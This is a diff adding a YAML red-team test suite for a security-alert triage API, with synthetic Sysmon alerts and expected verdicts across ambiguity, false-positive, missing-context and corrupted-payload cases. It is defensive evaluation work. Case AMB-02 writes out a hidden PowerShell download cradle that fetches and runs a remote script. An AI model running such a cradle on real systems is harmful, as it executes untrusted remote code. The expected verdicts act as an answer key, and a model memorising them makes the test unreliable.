@@ -1,0 +1,377 @@
+schema_version: 1
+ticket: S5-06
+issue: 47
+depends_on: S4-11
+purpose: >-
+  Red Team campaign against POST /analyze. Log injection is covered by the
+  S4-11 suite (tests/adversarial/log_prompt_injection, 13 cases), whose
+  observed failures are imported into the findings report. This file adds the
+  four other attack families of the ticket: ambiguity, false positives,
+  missing context and corrupted payloads. Every case states the HTTP status
+  and, for a report, the verdicts a careful SOC analyst would accept. All
+  alerts are SYNTHETIC (fake hosts, users, paths and addresses).
+
+# expect.status : one HTTP code or a list of acceptable codes.
+# expect.error_code : error code required when the status is not 200.
+# expect.verdict : acceptable verdicts, computed with rule 4.1 of
+#   docs/contracts/triage-api.md: INSUFFICIENT_EVIDENCE, PROBABLY_LEGITIMATE,
+#   NEEDS_INVESTIGATION, LIKELY_MALICIOUS.
+# markers : text that must never come back in an error body (S4-10).
+# Request: "alert" (+ "source", default sysmon), or a full "body", or "raw"
+#   (UTF-8 text sent as is), or "raw_latin1" (each character sent as one byte).
+#   "fill" replaces an alert field with a long string, "nest_depth" adds a
+#   nested object of that depth, "content_type" overrides application/json.
+#
+# finding_status: "<case id>:<finding code>" -> {status, fix, note}.
+#   Status is Open by default; allowed: Open, Fixed, Accepted risk, Won't fix.
+#   Change it here, then regenerate the report.
+finding_status: {}
+
+cases:
+  # ------------------------------------------------------------------
+  # 1. Ambiguity: the same facts fit an attack and a legitimate task
+  # ------------------------------------------------------------------
+  - id: AMB-01
+    category: ambiguity
+    title: PsExec run by an IT admin against a file server (admin task or lateral movement)
+    source: sysmon
+    alert:
+      _comment: SYNTHETIC alert. Fake host, user and paths.
+      EventID: 1
+      UtcTime: "2026-11-02 10:12:03.120"
+      Computer: WS-IT-007.lab.local
+      User: LAB\it_admin
+      Image: C:\Tools\PsExec64.exe
+      CommandLine: 'C:\Tools\PsExec64.exe \\SRV-FILE-01 -s ipconfig /all'
+      ParentImage: C:\Windows\System32\cmd.exe
+      ParentCommandLine: '"C:\Windows\System32\cmd.exe"'
+    expect:
+      status: 200
+      verdict: [NEEDS_INVESTIGATION, INSUFFICIENT_EVIDENCE]
+
+  - id: AMB-02
+    category: ambiguity
+    title: Image says notepad.exe but the command line is a hidden PowerShell download cradle
+    source: sysmon
+    alert:
+      _comment: SYNTHETIC alert. Image and CommandLine deliberately disagree.
+      EventID: 1
+      UtcTime: "2026-11-02 10:20:41.008"
+      Computer: WS-LAB-031.lab.local
+      User: LAB\user31
+      Image: C:\Windows\System32\notepad.exe
+      CommandLine: 'powershell.exe -NoP -W Hidden -c "IEX (New-Object Net.WebClient).DownloadString(''http://198.51.100.20/a.ps1'')"'
+      ParentImage: C:\Windows\explorer.exe
+    expect:
+      status: 200
+      verdict: [NEEDS_INVESTIGATION, LIKELY_MALICIOUS, INSUFFICIENT_EVIDENCE]
+
+  - id: AMB-03
+    category: ambiguity
+    title: Encoded PowerShell started by the software deployment agent as SYSTEM
+    source: sysmon
+    alert:
+      _comment: SYNTHETIC alert. Encoded commands are common in deployment tools.
+      EventID: 1
+      UtcTime: "2026-11-02 11:02:10.441"
+      Computer: WS-LAB-052.lab.local
+      User: NT AUTHORITY\SYSTEM
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -NoLogo -NonInteractive -ExecutionPolicy Bypass -EncodedCommand JABQAHIAbwBnAHIAZQBzAHMAUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnAA==
+      ParentImage: C:\Windows\CCM\CcmExec.exe
+    expect:
+      status: 200
+      verdict: [NEEDS_INVESTIGATION, PROBABLY_LEGITIMATE]
+
+  - id: AMB-04
+    category: ambiguity
+    title: Antivirus engine opening LSASS with a query-only access mask
+    source: sysmon
+    alert:
+      _comment: SYNTHETIC alert. 0x1010 is a read/query mask, not a dump.
+      EventID: 10
+      UtcTime: "2026-11-02 11:15:55.902"
+      Computer: WS-LAB-018.lab.local
+      SourceUser: NT AUTHORITY\SYSTEM
+      SourceImage: C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.24090.11-0\MsMpEng.exe
+      TargetImage: C:\Windows\System32\lsass.exe
+      GrantedAccess: "0x1010"
+      CallTrace: C:\Windows\SYSTEM32\ntdll.dll+9d4c4|C:\Windows\System32\KERNELBASE.dll+2c13e
+    expect:
+      status: 200
+      verdict: [NEEDS_INVESTIGATION, PROBABLY_LEGITIMATE, INSUFFICIENT_EVIDENCE]
+
+  # ------------------------------------------------------------------
+  # 2. False positives: benign activity that looks like an attack
+  # ------------------------------------------------------------------
+  - id: FP-01
+    category: false_positive
+    title: Inventory script run by a service account from the Task Scheduler service
+    source: sysmon
+    alert:
+      _comment: SYNTHETIC alert. Documented maintenance task.
+      EventID: 1
+      UtcTime: "2026-11-03 02:00:01.015"
+      Computer: SRV-APP-02.lab.local
+      User: LAB\svc_inventory
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Scripts\inventory.ps1
+      ParentImage: C:\Windows\System32\svchost.exe
+      ParentCommandLine: C:\Windows\system32\svchost.exe -k netsvcs -p -s Schedule
+    expect:
+      status: 200
+      verdict: [PROBABLY_LEGITIMATE, INSUFFICIENT_EVIDENCE]
+
+  - id: FP-02
+    category: false_positive
+    title: Windows Update log export run by SYSTEM from svchost
+    source: sysmon
+    alert:
+      _comment: SYNTHETIC alert. Built-in servicing command.
+      EventID: 1
+      UtcTime: "2026-11-03 03:10:44.300"
+      Computer: WS-LAB-061.lab.local
+      User: NT AUTHORITY\SYSTEM
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -ExecutionPolicy Restricted -Command "Get-WindowsUpdateLog -LogPath C:\Windows\Temp\wu.log"
+      ParentImage: C:\Windows\System32\svchost.exe
+    expect:
+      status: 200
+      verdict: [PROBABLY_LEGITIMATE, INSUFFICIENT_EVIDENCE]
+
+  - id: FP-03
+    category: false_positive
+    title: Interactive PowerShell opened by a developer in the code editor terminal
+    source: sysmon
+    alert:
+      _comment: SYNTHETIC alert. Editor terminal, no encoded or hidden flags.
+      EventID: 1
+      UtcTime: "2026-11-03 09:31:12.777"
+      Computer: WS-DEV-004.lab.local
+      User: LAB\dev01
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: '"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoLogo'
+      ParentImage: C:\Users\dev01\AppData\Local\Programs\Microsoft VS Code\Code.exe
+    expect:
+      status: 200
+      verdict: [PROBABLY_LEGITIMATE, INSUFFICIENT_EVIDENCE]
+
+  - id: FP-04
+    category: false_positive
+    title: Vendor updater connecting to its update server over HTTPS
+    source: sysmon
+    alert:
+      _comment: SYNTHETIC alert. Documentation addresses and example domain.
+      EventID: 3
+      UtcTime: "2026-11-03 10:05:09.120"
+      Computer: WS-LAB-023.lab.local
+      User: LAB\user12
+      Image: C:\Program Files\ExampleVendor\Updater\updater.exe
+      DestinationIp: 203.0.113.50
+      DestinationPort: 443
+      DestinationHostname: update.example.com
+    expect:
+      status: 200
+      verdict: [PROBABLY_LEGITIMATE, INSUFFICIENT_EVIDENCE]
+
+  # ------------------------------------------------------------------
+  # 3. Missing context: the decisive fields are absent
+  # ------------------------------------------------------------------
+  - id: CTX-01
+    category: missing_context
+    title: Process creation with only an event id
+    source: sysmon
+    alert:
+      EventID: 1
+    expect:
+      status: 200
+      verdict: [INSUFFICIENT_EVIDENCE]
+
+  - id: CTX-02
+    category: missing_context
+    title: PowerShell image without command line, parent or user
+    source: sysmon
+    alert:
+      EventID: 1
+      UtcTime: "2026-11-04 08:00:00.000"
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    expect:
+      status: 200
+      verdict: [INSUFFICIENT_EVIDENCE, NEEDS_INVESTIGATION]
+
+  - id: CTX-03
+    category: missing_context
+    title: Normalized alert with only the two mandatory fields
+    source: normalized
+    alert:
+      time: "2026-11-04T08:05:00Z"
+      event_id: 1
+    expect:
+      status: 200
+      verdict: [INSUFFICIENT_EVIDENCE]
+
+  - id: CTX-04
+    category: missing_context
+    title: LSASS as target without source process or access mask
+    source: sysmon
+    alert:
+      EventID: 10
+      UtcTime: "2026-11-04 08:10:00.000"
+      Computer: WS-LAB-040.lab.local
+      TargetImage: C:\Windows\System32\lsass.exe
+    expect:
+      status: 200
+      verdict: [INSUFFICIENT_EVIDENCE, NEEDS_INVESTIGATION]
+
+  - id: CTX-05
+    category: missing_context
+    title: JSON alert whose field names are not Sysmon names
+    source: json
+    alert:
+      proc_name: powershell.exe
+      args: -enc SQBFAFgA
+      host_name: WS-LAB-044
+    expect:
+      status: 200
+      verdict: [INSUFFICIENT_EVIDENCE, NEEDS_INVESTIGATION]
+
+  # ------------------------------------------------------------------
+  # 4. Corrupted payloads: the request itself is broken or hostile
+  # ------------------------------------------------------------------
+  - id: COR-01
+    category: corrupted_payload
+    title: Truncated JSON body
+    raw: '{"source": "sysmon", "language": "both", "alert": {"Computer": "WS-0'
+    expect:
+      status: 400
+      error_code: invalid_json
+
+  - id: COR-02
+    category: corrupted_payload
+    title: Invalid UTF-8 bytes inside a field
+    raw_latin1: "{\"source\": \"sysmon\", \"alert\": {\"User\": \"\xFF\xFE CORRUPT-MARKER-02\"}}"
+    markers: [CORRUPT-MARKER-02]
+    expect:
+      status: 400
+      error_code: invalid_json
+
+  - id: COR-03
+    category: corrupted_payload
+    title: Valid alert sent as text/plain
+    content_type: text/plain
+    source: sysmon
+    alert:
+      EventID: 1
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: CORRUPT-MARKER-03
+    markers: [CORRUPT-MARKER-03]
+    expect:
+      status: 415
+      error_code: unsupported_media_type
+
+  - id: COR-04
+    category: corrupted_payload
+    title: CommandLine of 70 000 characters (body above 64 KB)
+    source: sysmon
+    alert:
+      EventID: 1
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    fill: {field: CommandLine, char: A, count: 70000}
+    expect:
+      status: 413
+      error_code: payload_too_large
+
+  - id: COR-05
+    category: corrupted_payload
+    title: Alert nested 25 levels deep (limit is 20)
+    source: sysmon
+    alert:
+      EventID: 1
+    nest_depth: 25
+    expect:
+      status: 422
+      error_code: invalid_alert
+
+  - id: COR-06
+    category: corrupted_payload
+    title: Normalized alert with wrong types (time without offset, text event id, bad port)
+    source: normalized
+    alert:
+      time: "2026-11-04 10:00:00"
+      event_id: "3"
+      user: CORRUPT-MARKER-06
+      network:
+        destination_port: 70000
+    markers: [CORRUPT-MARKER-06]
+    expect:
+      status: 422
+      error_code: invalid_alert
+
+  - id: COR-07
+    category: corrupted_payload
+    title: NUL character inside the command line
+    source: sysmon
+    alert:
+      EventID: 1
+      UtcTime: "2026-11-04 10:05:00.000"
+      Computer: WS-LAB-070.lab.local
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: "powershell.exe -NoProfile -File C:\\Scripts\\a\0.ps1"
+      ParentImage: C:\Windows\explorer.exe
+    expect:
+      status: 200
+
+  - id: COR-08
+    category: corrupted_payload
+    title: Empty request body
+    raw: ""
+    expect:
+      status: 400
+      error_code: invalid_json
+
+  - id: COR-09
+    category: corrupted_payload
+    title: Alert is a list instead of an object
+    body:
+      source: sysmon
+      language: both
+      alert: [CORRUPT-MARKER-09]
+    markers: [CORRUPT-MARKER-09]
+    expect:
+      status: 422
+      error_code: invalid_alert
+
+  - id: COR-10
+    category: corrupted_payload
+    title: Unknown alert source format
+    body:
+      source: evtx
+      language: both
+      alert:
+        EventID: 1
+        CommandLine: CORRUPT-MARKER-10
+    markers: [CORRUPT-MARKER-10]
+    expect:
+      status: 422
+      error_code: invalid_alert
+
+  - id: COR-11
+    category: corrupted_payload
+    title: Lone UTF-16 surrogate escape in a JSON string
+    raw: '{"source": "sysmon", "language": "both", "alert": {"User": "\ud800 CORRUPT-MARKER-11"}}'
+    markers: [CORRUPT-MARKER-11]
+    expect:
+      status: [200, 400, 422]
+
+  - id: COR-12
+    category: corrupted_payload
+    title: Sysmon fields with wrong JSON types (number, list, object)
+    source: sysmon
+    alert:
+      EventID: not-a-number
+      Computer: 12345
+      User: [LAB\a, LAB\b]
+      CommandLine: {nested: CORRUPT-MARKER-12}
+    markers: [CORRUPT-MARKER-12]
+    expect:
+      status: [200, 422]
